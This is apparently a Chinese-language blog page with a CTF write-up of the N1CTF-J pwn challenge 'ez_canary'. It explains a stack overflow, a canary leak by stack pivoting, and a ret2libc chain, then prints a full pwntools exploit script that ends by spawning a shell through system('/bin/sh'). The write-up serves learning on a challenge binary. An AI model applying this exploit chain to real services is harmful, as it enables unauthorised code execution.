@@ -1,0 +1,166 @@
+<!DOCTYPE html><html lang="ch" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>题目复现 | 老北京大杀器</title><meta name="author" content="老北京大杀器"><meta name="copyright" content="老北京大杀器"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="ez_canary N1CTF-J题目两个漏洞点，一个gift_read存在栈溢出，但有金丝雀检查，一个绕过金丝雀在rbp[0]到rbp[15]的位置上写入16字节。程序交互用fork进行，限制5次连接。使用了栈迁移的新姿势，把返回地址换成原函数+8的地址，跳过push rbp mov rbp, rsp，实现两次leave rethandler + 188这个位置很有说法。其汇编代码： 12345">
+<meta property="og:type" content="article">
+<meta property="og:title" content="题目复现">
+<meta property="og:url" content="http://example.com/2026/01/27/blog10/index.html">
+<meta property="og:site_name" content="老北京大杀器">
+<meta property="og:description" content="ez_canary N1CTF-J题目两个漏洞点，一个gift_read存在栈溢出，但有金丝雀检查，一个绕过金丝雀在rbp[0]到rbp[15]的位置上写入16字节。程序交互用fork进行，限制5次连接。使用了栈迁移的新姿势，把返回地址换成原函数+8的地址，跳过push rbp mov rbp, rsp，实现两次leave rethandler + 188这个位置很有说法。其汇编代码： 12345">
+<meta property="og:locale">
+<meta property="og:image" content="http://example.com/img/20251030210753.jpg">
+<meta property="article:published_time" content="2026-01-26T16:00:00.000Z">
+<meta property="article:modified_time" content="2026-01-27T06:47:30.513Z">
+<meta property="article:author" content="老北京大杀器">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://example.com/img/20251030210753.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "题目复现",
+  "url": "http://example.com/2026/01/27/blog10/",
+  "image": "http://example.com/img/20251030210753.jpg",
+  "datePublished": "2026-01-26T16:00:00.000Z",
+  "dateModified": "2026-01-27T06:47:30.513Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "老北京大杀器",
+      "url": "http://example.com"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/20251030210753.jpg"><link rel="canonical" href="http://example.com/2026/01/27/blog10/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.5.1"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.1.0/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: 'Copy Successful',
+    error: 'Copy Failed',
+    noSupport: 'Browser Not Supported'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: 'Just now',
+    min: 'minutes ago',
+    hour: 'hours ago',
+    day: 'days ago',
+    month: 'months ago'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.12.0/dist/infinitegrid.min.js',
+    buttonText: 'Load More'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '题目复现',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><meta name="generator" content="Hexo 7.3.0"></head><body><div id="web_bg" style="background-image: url(/img/20251030210816.jpg);"></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">老北京大杀器</span></a><a class="nav-page-title" href="/"><span class="site-name">题目复现</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  Back to Home</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">题目复现</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">Created</span><time class="post-meta-date-created" datetime="2026-01-26T16:00:00.000Z" title="Created 2026-01-27 00:00:00">2026-01-27</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">Updated</span><time class="post-meta-date-updated" datetime="2026-01-27T06:47:30.513Z" title="Updated 2026-01-27 14:47:30">2026-01-27</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">Post Views:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="ez-canary-N1CTF-J"><a href="#ez-canary-N1CTF-J" class="headerlink" title="ez_canary N1CTF-J"></a>ez_canary N1CTF-J</h1><p>题目两个漏洞点，一个gift_read存在栈溢出，但有金丝雀检查，一个绕过金丝雀在rbp[0]到rbp[15]的位置上写入16字节。<br>程序交互用fork进行，限制5次连接。<br>使用了栈迁移的新姿势，把返回地址换成原函数+8的地址，跳过push rbp mov rbp, rsp，实现两次leave ret<br>handler + 188这个位置很有说法。其汇编代码：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">mov     rax, 2073692073696854h</span><br><span class="line">mov     rdx, 217972616E6163h</span><br><span class="line">mov     qword ptr [rbp+s], rax</span><br><span class="line">mov     [rbp+var_18], rdx</span><br><span class="line">lea     rax, [rbp+s]  #####这里是handler + 188</span><br><span class="line">mov     rdi, rax        ; s</span><br><span class="line">call    _strlen</span><br><span class="line">mov     rdx, rax        ; n</span><br><span class="line">lea     rax, [rbp+s]</span><br><span class="line">mov     rsi, rax        ; buf</span><br><span class="line">mov     edi, 1          ; fd</span><br><span class="line">call    _write</span><br></pre></td></tr></table></figure>
+<p>从标记处往上，实现了strcpy，把字符串’This is canary!’复制到栈上的字符串s的位置，从标记处截断开始，是把字符串s打印出来，经过栈迁移这个位置就是canary<br>exp:</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line">context(arch = <span class="string">&#x27;amd64&#x27;</span>, os = <span class="string">&#x27;linux&#x27;</span>, log_level = <span class="string">&#x27;debug&#x27;</span>)</span><br><span class="line"></span><br><span class="line">server = process(<span class="string">&quot;./server&quot;</span>)</span><br><span class="line">p = process(<span class="string">&quot;./client&quot;</span>)</span><br><span class="line">sleep(<span class="number">0.1</span>)</span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&quot;./server&quot;</span>)</span><br><span class="line">libc = ELF(<span class="string">&quot;../libc-2.31.so&quot;</span>)</span><br><span class="line"></span><br><span class="line">handler = <span class="number">0x40147e</span></span><br><span class="line">gift_read = <span class="number">0x401451</span></span><br><span class="line">p.sendlineafter(<span class="string">b&#x27;functions?\n&#x27;</span>,<span class="string">b&#x27;0&#x27;</span>)</span><br><span class="line">payload = p64(<span class="number">0x404800</span>) + p64(handler + <span class="number">8</span>)</span><br><span class="line">p.send(payload)</span><br><span class="line"></span><br><span class="line">p.sendlineafter(<span class="string">b&#x27;functions?\n&#x27;</span>,<span class="string">b&#x27;0&#x27;</span>)</span><br><span class="line">payload = p64(<span class="number">0x404819</span>) + p64(handler + <span class="number">188</span>)</span><br><span class="line">p.send(payload)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">p.recvuntil(<span class="string">b&#x27;[Server]: This is canary!&#x27;</span>) <span class="comment">##这里是上个handler + 8的缓冲区中遗留的，并非handler + 188打印</span></span><br><span class="line">p.recvuntil(<span class="string">b&#x27; &#x27;</span>)</span><br><span class="line">canary = u64(p.recv(<span class="number">7</span>).rjust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>))</span><br><span class="line"><span class="built_in">print</span>(<span class="built_in">hex</span>(canary))</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">p.close()  <span class="comment">##可连接5次，直接关闭重连即可。</span></span><br><span class="line">p = process(<span class="string">&quot;./client&quot;</span>)</span><br><span class="line">sleep(<span class="number">0.1</span>)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">p.sendlineafter(<span class="string">b&#x27;functions?\n&#x27;</span>,<span class="string">b&#x27;1&#x27;</span>) <span class="comment">##有了canary，可以选择更多空间的栈溢出。</span></span><br><span class="line">p.recvuntil(<span class="string">b&#x27;[Server]: This is canary!&#x27;</span>)</span><br><span class="line">payload = <span class="string">b&#x27;a&#x27;</span> * <span class="number">0x38</span> + p64(canary) + p64(<span class="number">0x404840</span>) + p64(<span class="number">0x401893</span>) + p64(elf.got[<span class="string">&#x27;puts&#x27;</span>]) + p64(elf.plt[<span class="string">&#x27;puts&#x27;</span>]) + p64(gift_read)</span><br><span class="line">p.send(payload)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">p.recvuntil(<span class="string">b&#x27;[Server]: &#x27;</span>)</span><br><span class="line">puts_got = u64(p.recv(<span class="number">6</span>).ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>))</span><br><span class="line">log.success(<span class="string">f&quot;puts_got: <span class="subst">&#123;<span class="built_in">hex</span>(puts_got)&#125;</span>&quot;</span>)</span><br><span class="line">libc_base = puts_got - libc.sym[<span class="string">&#x27;puts&#x27;</span>]</span><br><span class="line">libc.address = libc_base</span><br><span class="line">log.success(<span class="string">f&quot;libc_base: <span class="subst">&#123;<span class="built_in">hex</span>(libc_base)&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line">p.close()</span><br><span class="line">p = process(<span class="string">&quot;./client&quot;</span>)</span><br><span class="line">sleep(<span class="number">0.1</span>)</span><br><span class="line"></span><br><span class="line">binsh = <span class="built_in">next</span>(libc.search(<span class="string">b&#x27;/bin/sh&#x27;</span>))</span><br><span class="line"></span><br><span class="line">p.sendlineafter(<span class="string">b&#x27;functions?\n&#x27;</span>,<span class="string">b&#x27;1&#x27;</span>)</span><br><span class="line">p.recvuntil(<span class="string">b&#x27;[Server]: This is canary!&#x27;</span>)</span><br><span class="line"><span class="built_in">print</span>(<span class="built_in">hex</span>(libc.sym[<span class="string">&#x27;puts&#x27;</span>]))</span><br><span class="line">payload = <span class="string">b&#x27;a&#x27;</span> * <span class="number">0x38</span> + p64(canary) + p64(<span class="number">0x404840</span>) + p64(<span class="number">0x40101a</span>) + p64(<span class="number">0x401893</span>) + p64(binsh) + p64(libc.sym[<span class="string">&#x27;system&#x27;</span>])</span><br><span class="line">p.send(payload)</span><br><span class="line"></span><br><span class="line">p.interactive()</span><br></pre></td></tr></table></figure>
+
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>Author: </span><span class="post-copyright-info"><a href="http://example.com">老北京大杀器</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>Link: </span><span class="post-copyright-info"><a href="http://example.com/2026/01/27/blog10/">http://example.com/2026/01/27/blog10/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>Copyright Notice: </span><span class="post-copyright-info">All articles on this blog are licensed under <a target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">CC BY-NC-SA 4.0</a> unless otherwise stated.</span></div></div><div class="tag_share"><div class="post-share"><div class="social-share" data-image="/img/20251030210753.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2025/11/28/blog9/" title="WM_CLASS(STRING)现代Linux桌面环境解决应用程序任务栏固定以及图标显示问题"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">Next</div><div class="info-item-2">WM_CLASS(STRING)现代Linux桌面环境解决应用程序任务栏固定以及图标显示问题</div></div><div class="info-2"><div class="info-item-1">问题：linux下载的软件（用下载包下载并非官方应用商店）打开时无法在任务栏显示图标，只有一个齿轮图标，看起来不方便，而且无法固定到任务栏解决：创建 .desktop 启动器文件 以野生破解版IDApro为例 在&#x2F;usr&#x2F;share&#x2F;applications下创建ida.desktopnano ./ida.desktop写入：12345678[Desktop Entry]Name=idaExec=&quot;/home/mlq/下载/IDA Pro-v9.0 RC1-Linux (2)/ida&quot;Icon=/home/mlq/下载/IDA Pro-v9.0 RC1-Linux (2)/appico.pngType=ApplicationCategories=UtilityTerminal=falseStartupWMClass=IDA 注意：Exec&#x3D;”&#x2F;home&#x2F;mlq&#x2F;下载&#x2F;IDA Pro-v9.0 RC1-Linux (2)&#x2F;ida”如果路径中存在空格，Exec字段必须用”“包...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/20251030210753.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">老北京大杀器</div><div class="author-info-description">枕风宿雪多年，我与虎谋早餐</div><div class="site-data"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">11</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">0</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">0</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xxxxxx"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>Announcement</span></div><div class="announcement_content">This is a stupid announcement</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>Contents</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#ez-canary-N1CTF-J"><span class="toc-number">1.</span> <span class="toc-text">ez_canary N1CTF-J</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>Recent Posts</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/01/27/blog10/" title="题目复现">题目复现</a><time datetime="2026-01-26T16:00:00.000Z" title="Created 2026-01-27 00:00:00">2026-01-27</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2025/11/28/blog9/" title="WM_CLASS(STRING)现代Linux桌面环境解决应用程序任务栏固定以及图标显示问题">WM_CLASS(STRING)现代Linux桌面环境解决应用程序任务栏固定以及图标显示问题</a><time datetime="2025-11-27T16:00:00.000Z" title="Created 2025-11-28 00:00:00">2025-11-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2025/11/27/blog8/" title="fmt &amp; pivot">fmt &amp; pivot</a><time datetime="2025-11-26T16:00:00.000Z" title="Created 2025-11-27 00:00:00">2025-11-27</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2025/11/17/blog6/" title="目前进度">目前进度</a><time datetime="2025-11-16T16:00:00.000Z" title="Created 2025-11-17 00:00:00">2025-11-17</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2025/11/17/blog7/" title="SomeNotes">SomeNotes</a><time datetime="2025-11-16T16:00:00.000Z" title="Created 2025-11-17 00:00:00">2025-11-17</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By 老北京大杀器</span><span class="framework-info"><span>Framework </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 7.3.0</a><span class="footer-separator">|</span><span>Theme </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.5.1</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="Reading Mode"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="Toggle Between Light and Dark Mode"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="Toggle Between Single-column and Double-column"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="Settings"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="Table of Contents"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="Back to Top"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.1"></script><script src="/js/main.js?v=5.5.1"></script><div class="js-pjax"></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
